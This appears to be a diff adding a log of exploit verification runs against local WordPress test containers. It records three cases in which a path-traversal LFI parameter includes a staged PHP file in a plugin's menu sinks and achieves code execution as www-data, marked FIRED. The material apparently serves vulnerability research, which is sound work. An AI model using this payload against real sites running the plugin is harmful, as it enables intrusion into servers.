@@ -1,0 +1,33 @@
+================================================================================
+CASE: wp19 3.0.19 Sink B (wpc-location-menu)
+container : wp19  (http://127.0.0.1:8019)
+method    : LFI includes the staging file /tmp/rce-marker.php (style=../../../../../../../../../tmp/rce-marker)
+request   : GET http://127.0.0.1:8019/rce-0a847b1c67/
+marker    : WPCAFE-RCE-Linux cae8828ea1b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+exec_user : www-data
+verdict   : FIRED
+------------------------------------------------------------------ response --
+;php_dir&#8221;;s:171:&#8221;/WPCAFE-RCE-Linux cae8828ea1b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+
+================================================================================
+CASE: wp19 3.0.19 Sink C (wpc-menu-tab)
+container : wp19  (http://127.0.0.1:8019)
+method    : LFI includes the staging file /tmp/rce-marker.php (style=../../../../../../../../../tmp/rce-marker)
+request   : GET http://127.0.0.1:8019/rce-81d8f326bc/
+marker    : WPCAFE-RCE-Linux cae8828ea1b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+exec_user : www-data
+verdict   : FIRED
+------------------------------------------------------------------ response --
+;php_dir&#8221;;s:171:&#8221;/WPCAFE-RCE-Linux cae8828ea1b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+
+================================================================================
+CASE: wp18 3.0.18 Sink A (wpc-menu)
+container : wp18  (http://127.0.0.1:8018)
+method    : LFI includes the staging file /tmp/rce-marker.php (style=../../../../../../../../../tmp/rce-marker)
+request   : GET http://127.0.0.1:8018/rce-a7b76d2ab4/
+marker    : WPCAFE-RCE-Linux 5f34652632b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+exec_user : www-data
+verdict   : FIRED
+------------------------------------------------------------------ response --
+;php_dir&#8221;;s:171:&#8221;/WPCAFE-RCE-Linux 5f34652632b5 6.8.0-124-generic #124-Ubuntu SMP PREEMPT_DYNAMIC Tue May 26 13:00:45 UTC 2026 x86_64-www-data
+
